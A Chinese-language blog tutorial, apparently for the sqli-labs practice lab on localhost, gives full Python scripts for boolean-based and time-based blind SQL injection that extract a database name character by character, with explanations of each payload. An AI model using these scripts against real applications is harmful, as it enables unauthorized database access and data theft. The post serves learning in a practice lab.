@@ -1,0 +1,157 @@
+<!DOCTYPE html><html lang="zh-CN"><head><meta charset="utf-8"/><meta name="viewport" content="width=device-width, initial-scale=1.0"/><meta name="keyword"/><meta name="description" content="盲注脚本运行脚本 在命令行，cd 到这个 py 文件所在文件夹 1234# 示例，路径换成你自己的cd D:\盲注脚本python bool_sqli.py# 或者 python3 bool_sqli.py    布尔盲注1234567891011121314151617181920212223242526import requestsurl &#x3D; &quot;http:&#x2F;&#x2F;localhost&#x2F;sq">
+<meta property="og:type" content="article">
+<meta property="og:title" content="盲注脚本">
+<meta property="og:url" content="https://2610-renshen.github.io/2026/12/16/%E7%9B%B2%E6%B3%A8%E8%84%9A%E6%9C%AC/index.html">
+<meta property="og:site_name" content="Hexo">
+<meta property="og:description" content="盲注脚本运行脚本 在命令行，cd 到这个 py 文件所在文件夹 1234# 示例，路径换成你自己的cd D:\盲注脚本python bool_sqli.py# 或者 python3 bool_sqli.py    布尔盲注1234567891011121314151617181920212223242526import requestsurl &#x3D; &quot;http:&#x2F;&#x2F;localhost&#x2F;sq">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2026-12-16T12:03:09.000Z">
+<meta property="article:modified_time" content="2026-12-16T13:34:28.067Z">
+<meta name="twitter:card" content="summary"><title>盲注脚本 - MEOW - 可爱明亮的Hexo主题</title><link rel="shortcut icon" href="/img/site-icon.png">
+<link rel="stylesheet" href="/css/style.css" id="dm-light">
+
+
+<link rel="stylesheet" href="https://cdn.bootcdn.net/ajax/libs/font-awesome/6.4.2/css/all.min.css">
+
+<script src="//busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js" async></script>
+<meta name="generator" content="Hexo 8.1.2"></head><body><header><div class="top-nav" ondblclick="scrollToTop()"><div class="nav-info"><div class="nav-icon"><img id="nav-icon" src="/img/site-icon.png"/></div><div class="nav-title"><a id="nav-title" href="/" title="主页">Hexo</a></div></div><div class="nav-ribbon"><div class="top-menu-expanded"><a class="top-menu-item" href="/archives"><span>归档</span></a><a class="top-menu-item" href="/categories"><span>分类</span></a><a class="top-menu-item" href="/tags"><span>标签</span></a><a class="top-menu-item" href="/about"><span>关于</span></a></div><div id="top-menu-btn" onclick="openTopMenu()" title="打开菜单"><i class="fa-solid fa-bars fa-lg"></i></div></div></div></header><div id="top-menu-hidden"><div class="menu-hidden-content"><div class="menu-hidden-nav"><a class="menu-hidden-item" href="/archives"><i class="fa-solid fa-box-archive fa-sm"></i><span>归档</span></a><a class="menu-hidden-item" href="/categories"><i class="fa-regular fa-folder-open fa-sm"></i><span>分类</span></a><a class="menu-hidden-item" href="/tags"><i class="fa-solid fa-tags fa-sm"></i><span>标签</span></a><a class="menu-hidden-item" href="/about"><i class="fa-solid fa-paw fa-sm"></i><span>关于</span></a></div></div><div class="menu-hidden-blank" onclick="closeTopMenu()"></div></div>
+<div class="blog-info"><div class="blog-pic"><img id="blog-pic" src="/img/site-icon.png"/></div><div class="blog-title"><i class="fa-solid fa-paw fa-2xs fa-rotate-by"></i><span>MEOW</span><i class="fa-solid fa-paw fa-2xs fa-rotate-by"></i></div></div><div class="main"><div class="main-content"><article class="post"><div class="post-title"><h1><i class="fa-solid fa-paw"></i>盲注脚本</h1></div><div class="post-info"><div class="post-info-first-line"><div class="post-date"><i class="icon fa-regular fa-calendar-plus" title="发布日期"></i><time class="publish-time">2026-12-16</time><i class="icon fa-regular fa-calendar-check" title="更新日期"></i><time class="update-time">2026-12-16</time></div>
+
+</div><div class="post-info-second-line">
+<div class="post-word-count"><i class="icon fa-solid fa-pen-to-square"></i><span>全文约1.1K字</span></div><div class="pageview-post"><i class="icon fa-regular fa-eye"></i><span id="busuanzi_container_page_pv">阅读次数: <span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner"></i></span></span></div></div></div><div class="post-content"><h1 id="盲注脚本"><a href="#盲注脚本" class="headerlink" title="盲注脚本"></a>盲注脚本</h1><p>运行脚本</p>
+<p>在命令行，cd 到这个 py 文件所在文件夹</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"># 示例，路径换成你自己的</span><br><span class="line">cd D:\盲注脚本</span><br><span class="line">python bool_sqli.py</span><br><span class="line"># 或者 python3 bool_sqli.py</span><br></pre></td></tr></table></figure>
+
+
+
+<h2 id="布尔盲注"><a href="#布尔盲注" class="headerlink" title="布尔盲注"></a>布尔盲注</h2><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> requests</span><br><span class="line"></span><br><span class="line">url = <span class="string">&quot;http://localhost/sqli-labs/Less-8/?id=1&quot;</span> <span class="comment">#根据页面修改</span></span><br><span class="line">true_mark = <span class="string">&quot;You are in&quot;</span>  <span class="comment"># 根据页面修改</span></span><br><span class="line">result = <span class="string">&quot;&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 先猜数据库长度</span></span><br><span class="line">db_len = <span class="number">0</span></span><br><span class="line"><span class="keyword">for</span> l <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">1</span>, <span class="number">30</span>):</span><br><span class="line">    payload = <span class="string">f&quot;&#x27; and length(database())=<span class="subst">&#123;l&#125;</span>#&quot;</span></span><br><span class="line">    r = requests.get(url + payload, timeout=<span class="number">8</span>)</span><br><span class="line">    <span class="keyword">if</span> true_mark <span class="keyword">in</span> r.text:</span><br><span class="line">        db_len = l</span><br><span class="line">        <span class="keyword">break</span></span><br><span class="line"><span class="built_in">print</span>(<span class="string">f&quot;数据库长度：<span class="subst">&#123;db_len&#125;</span>&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 逐字符猜数据库名</span></span><br><span class="line"><span class="keyword">for</span> pos <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">1</span>, db_len + <span class="number">1</span>):</span><br><span class="line">    <span class="keyword">for</span> asc <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">32</span>, <span class="number">127</span>):</span><br><span class="line">        payload = <span class="string">f&quot;&#x27; and ascii(substr(database(),<span class="subst">&#123;pos&#125;</span>,1))=<span class="subst">&#123;asc&#125;</span>#&quot;</span> </span><br><span class="line">        r = requests.get(url + payload, timeout=<span class="number">8</span>)</span><br><span class="line">        <span class="keyword">if</span> true_mark <span class="keyword">in</span> r.text:</span><br><span class="line">            result += <span class="built_in">chr</span>(asc)</span><br><span class="line">            <span class="built_in">print</span>(<span class="string">f&quot;已拿到：<span class="subst">&#123;result&#125;</span>&quot;</span>)</span><br><span class="line">            <span class="keyword">break</span></span><br><span class="line"><span class="built_in">print</span>(<span class="string">&quot;数据库名：&quot;</span>, result)</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><p><code>url</code>：靶场地址，<code>id=1</code> 是原来正常的参数</p>
+</li>
+<li><p><code>true_mark</code>：判断标记，SQL 条件为真的时候，页面里才会出现这句话</p>
+</li>
+<li><p><code>result</code>：空字符串，后面用来拼接猜出来的数据库名字</p>
+<h3 id="猜数据库长度"><a href="#猜数据库长度" class="headerlink" title="猜数据库长度"></a>猜数据库长度</h3></li>
+</ul>
+<ol>
+<li><p><code>for l in range(1,30)</code>：l 依次取 1、2、3…… 最多试到 29，假设库名不会很长</p>
+</li>
+<li><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">payload = f&quot;&#x27; and length(database())=&#123;l&#125;#&quot;</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><code>&#39;</code>：闭合前面原 SQL 语句里的单引号（Less-8 是字符型单引号注入）</li>
+<li><code>length(database())</code>：MySQL 函数，返回当前数据库名字的字符数量</li>
+<li><code>and ...</code>：追加条件，只有前面正常 <code>id=1</code> <strong>并且</strong>长度等于 <code>l</code>，整个条件才成立</li>
+<li><code>#</code>：MySQL 注释，把后面原本的 SQL 内容注释掉，避免干扰</li>
+</ul>
+</li>
+<li><p><code>r = requests.get(...)</code>：把 <code>url + payload</code> 拼起来，访问这个链接，拿到页面返回，放到变量 <code>r</code></p>
+</li>
+<li><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">if true_mark in r.text</span><br></pre></td></tr></table></figure>
+
+<p>：如果返回的网页文本里面包含 </p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">You are in</span><br></pre></td></tr></table></figure>
+
+<p>，说明条件成立 → 长度猜对了</p>
+<ul>
+<li>把 <code>db_len</code> 赋值成当前的 <code>l</code></li>
+<li><code>break</code>：跳出循环，不用继续试更长的了</li>
+</ul>
+</li>
+</ol>
+<h3 id="逐字符猜数据库名"><a href="#逐字符猜数据库名" class="headerlink" title="逐字符猜数据库名"></a>逐字符猜数据库名</h3><ul>
+<li>外层 <code>pos</code>：代表第几个字符，第 1 位、第 2 位…… 一直到库名总长度</li>
+<li>内层 <code>asc</code>：ASCII 码，从 32 到 126，覆盖空格、数字、大小写字母、符号</li>
+</ul>
+<p>重点 MySQL 函数：</p>
+<ul>
+<li><code>substr(字符串, 起始位置, 取几个)</code> <code>substr(database(),pos,1)</code>：取出数据库名字里，第 <code>pos</code> 位置上的1 个字符</li>
+<li><code>ascii(字符)</code>：把这个字符转成对应的 ASCII 数字，比如 <code>s</code> → 115</li>
+<li>我们拿 <code>asc</code> 和它对比：相等 → 条件成立 → 页面出现 <code>You are in</code></li>
+</ul>
+<p>命中之后：</p>
+<ul>
+<li><code>chr(asc)</code>：把 ASCII 数字变回字符，<code>115</code> → <code>&#39;s&#39;</code></li>
+<li><code>result += chr(asc)</code>：拼到结果字符串后面</li>
+<li><code>break</code>：内层循环停止，去猜下一个位置的字符</li>
+</ul>
+<p>最后循环跑完，<code>result</code> 就是完整库名。</p>
+<h2 id="时间盲注"><a href="#时间盲注" class="headerlink" title="时间盲注"></a>时间盲注</h2><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> requests</span><br><span class="line"><span class="keyword">import</span> time</span><br><span class="line"></span><br><span class="line">url = <span class="string">&quot;http://localhost/sqli-labs/Less-9/?id=1&quot;</span></span><br><span class="line">delay = <span class="number">3</span></span><br><span class="line">result = <span class="string">&quot;&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 猜长度</span></span><br><span class="line">db_len = <span class="number">0</span></span><br><span class="line"><span class="keyword">for</span> l <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">1</span>, <span class="number">30</span>):</span><br><span class="line">    payload = <span class="string">f&quot;&#x27; and if(length(database())=<span class="subst">&#123;l&#125;</span>,sleep(<span class="subst">&#123;delay&#125;</span>),0)#&quot;</span></span><br><span class="line">    start = time.time()</span><br><span class="line">    <span class="keyword">try</span>:</span><br><span class="line">        requests.get(url + payload, timeout=delay + <span class="number">1</span>)</span><br><span class="line">    <span class="keyword">except</span> requests.exceptions.Timeout:</span><br><span class="line">        db_len = l</span><br><span class="line">        <span class="keyword">break</span></span><br><span class="line">    cost = time.time() - start</span><br><span class="line">    <span class="keyword">if</span> cost &gt;= delay - <span class="number">0.5</span>:</span><br><span class="line">        db_len = l</span><br><span class="line">        <span class="keyword">break</span></span><br><span class="line"><span class="built_in">print</span>(<span class="string">f&quot;数据库长度：<span class="subst">&#123;db_len&#125;</span>&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 猜字符</span></span><br><span class="line"><span class="keyword">for</span> pos <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">1</span>, db_len + <span class="number">1</span>):</span><br><span class="line">    <span class="keyword">for</span> asc <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">32</span>, <span class="number">127</span>):</span><br><span class="line">        payload = <span class="string">f&quot;&#x27; and if(ascii(substr(database(),<span class="subst">&#123;pos&#125;</span>,1))=<span class="subst">&#123;asc&#125;</span>,sleep(<span class="subst">&#123;delay&#125;</span>),0)#&quot;</span></span><br><span class="line">        start = time.time()</span><br><span class="line">        hit = <span class="literal">False</span></span><br><span class="line">        <span class="keyword">try</span>:</span><br><span class="line">            requests.get(url + payload, timeout=delay + <span class="number">1</span>)</span><br><span class="line">        <span class="keyword">except</span> requests.exceptions.Timeout:</span><br><span class="line">            hit = <span class="literal">True</span></span><br><span class="line">        <span class="keyword">else</span>:</span><br><span class="line">            <span class="keyword">if</span> time.time() - start &gt;= delay - <span class="number">0.5</span>:</span><br><span class="line">                hit = <span class="literal">True</span></span><br><span class="line">        <span class="keyword">if</span> hit:</span><br><span class="line">            result += <span class="built_in">chr</span>(asc)</span><br><span class="line">            <span class="built_in">print</span>(<span class="string">f&quot;已拿到：<span class="subst">&#123;result&#125;</span>&quot;</span>)</span><br><span class="line">            <span class="keyword">break</span></span><br><span class="line"><span class="built_in">print</span>(<span class="string">&quot;数据库名：&quot;</span>, result)</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><code>url</code>：正常能跑通的地址，<code>id=1</code> 是原来就有的参数</li>
+<li><code>true_mark</code>：<strong>眼睛</strong>。条件为真时页面才会出现的文字。Less-8 里是 <code>You are in...........</code></li>
+<li><code>result</code>：空盒子，猜出来的字一个个往里放</li>
+</ul>
+<blockquote>
+<p><code>true_mark</code> 写错一个空格就永远匹配不到，脚本会一直输出 “长度为 0”。另外 Less-8 页面顶部那个 <code>Welcome Dhakkan</code> 是<strong>每次都显示</strong>的固定头部，不能用</p>
+</blockquote>
+<h3 id="猜数据库长度-1"><a href="#猜数据库长度-1" class="headerlink" title="猜数据库长度"></a>猜数据库长度</h3><table>
+<thead>
+<tr>
+<th align="left">部分</th>
+<th align="left">作用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left"><code>for l in range(1,30)</code></td>
+<td align="left">依次假设库名长度 1、2、3……</td>
+</tr>
+<tr>
+<td align="left"><code>&#39;</code></td>
+<td align="left">闭合原语句 <code>WHERE id=&#39;1&#39;</code> 那个单引号</td>
+</tr>
+<tr>
+<td align="left"><code>and length(database())={l}</code></td>
+<td align="left">追加条件：库名长度等于 l 吗？</td>
+</tr>
+<tr>
+<td align="left"><code>--+</code></td>
+<td align="left">注释掉后面残留的 <code>&#39; LIMIT 0,1</code>，否则语法报错</td>
+</tr>
+<tr>
+<td align="left"><code>true_mark in r.text</code></td>
+<td align="left">页面上出现标记 &#x3D; 条件为真 &#x3D; 猜对了</td>
+</tr>
+<tr>
+<td align="left"><code>break</code></td>
+<td align="left">猜对就停，不必试更长的</td>
+</tr>
+</tbody></table>
+</div><div class="post-end"><div class="post-prev"></div><div class="post-next"><a href="/2026/12/14/php%E4%BC%AA%E5%8D%8F%E8%AE%AE/" title="下一篇文章"><i class="fa-solid fa-chevron-right fa-lg"></i></a></div></div></article><div id="post-toc"><aside class="toc-aside"><div class="toc-title"><span><i class="fa-solid fa-paw"></i>目录</span></div><div class="toc-container" id="toc-body"><ol class="toc-content"><li class="toc-content-item toc-content-level-1"><a class="toc-content-link" href="#%E7%9B%B2%E6%B3%A8%E8%84%9A%E6%9C%AC"><span class="toc-content-number">1.</span> <span class="toc-content-text">盲注脚本</span></a><ol class="toc-content-child"><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E5%B8%83%E5%B0%94%E7%9B%B2%E6%B3%A8"><span class="toc-content-number">1.1.</span> <span class="toc-content-text">布尔盲注</span></a><ol class="toc-content-child"><li class="toc-content-item toc-content-level-3"><a class="toc-content-link" href="#%E7%8C%9C%E6%95%B0%E6%8D%AE%E5%BA%93%E9%95%BF%E5%BA%A6"><span class="toc-content-number">1.1.1.</span> <span class="toc-content-text">猜数据库长度</span></a></li><li class="toc-content-item toc-content-level-3"><a class="toc-content-link" href="#%E9%80%90%E5%AD%97%E7%AC%A6%E7%8C%9C%E6%95%B0%E6%8D%AE%E5%BA%93%E5%90%8D"><span class="toc-content-number">1.1.2.</span> <span class="toc-content-text">逐字符猜数据库名</span></a></li></ol></li><li class="toc-content-item toc-content-level-2"><a class="toc-content-link" href="#%E6%97%B6%E9%97%B4%E7%9B%B2%E6%B3%A8"><span class="toc-content-number">1.2.</span> <span class="toc-content-text">时间盲注</span></a><ol class="toc-content-child"><li class="toc-content-item toc-content-level-3"><a class="toc-content-link" href="#%E7%8C%9C%E6%95%B0%E6%8D%AE%E5%BA%93%E9%95%BF%E5%BA%A6-1"><span class="toc-content-number">1.2.1.</span> <span class="toc-content-text">猜数据库长度</span></a></li></ol></li></ol></li></ol></div></aside><div class="toc-blank" onclick="tocToggle()"></div></div></div></div><div id="tool-bar"><div id="tool-bar-main"><div id="tool-toggle" onclick="toolToggle()" title="设置"><i class="fa-solid fa-gear"></i></div><div id="toc-toggle" onclick="tocToggle()" title="目录"><i class="fa-solid fa-list-ul"></i></div><div id="back-to-top" onclick="scrollToTop()" title="返回顶部"><i class="fa-solid fa-chevron-up"></i></div></div><div id="tool-bar-more" style="display: none;"><div id="darkmode-switch" onclick="darkmodeSwitch()" title="深色模式"><i class="fa-solid fa-circle-half-stroke"></i></div><div id="font-size-increase" onclick="fontSizeIncrease()" title="放大字体"><i class="fa-solid fa-plus"></i></div><div id="font-size-decrease" onclick="fontSizeDecrease()" title="缩小字体"><i class="fa-solid fa-minus"></i></div></div></div><footer><div class="footer-content"><div class="copyright-info"><i class="fa-regular fa-copyright fa-xs"></i><span>2026 </span></div><div class="pageview-site"><span id="busuanzi_container_site_pv">总访问量 : <span id="busuanzi_value_site_pv"><i class="fa-solid fa-spinner"></i></span></span><span id="busuanzi_container_site_uv">总访客数 : <span id="busuanzi_value_site_uv"><i class="fa-solid fa-spinner"></i></span></span></div></div></footer>
+<script>const GLOBAL_CONFIG = {
+  comment: { theme: ''}
+}
+</script>
+<script src="/js/third-party/darkmode.js"></script>
+<script>var options = {
+  dark: '/css/darkmode.css',
+  startAt: '24:00',
+  endAt: '06:00',
+  checkSystemScheme: 'false',
+  saveOnToggle: 'true'
+};
+var darkMode = new DarkMode(options);
+// change comment theme synchronously 同步修改评论区主题
+if (darkMode.getMode() == "dark" && (false || false)) {
+  if (document.getElementById('comment')) {
+    document.getElementById('comment').getElementsByTagName('script')[0].setAttribute('data-theme', 'noborder_dark');
+  }
+}
+</script><script>if (localStorage.getItem('font-size')) {
+  document.querySelector('.post-content').style.fontSize = localStorage.getItem('font-size') + 'px';
+}
+</script>
+<script src="/js/theme/tool-bar.js"></script>
+
+
+<script src="/js/theme/menu.js"></script>
+
+
+<script src="/js/third-party/clipboard.min.js"></script>
+
+
+<script src="/js/theme/copy.js"></script>
+<script>copyCode();
+</script></body></html>
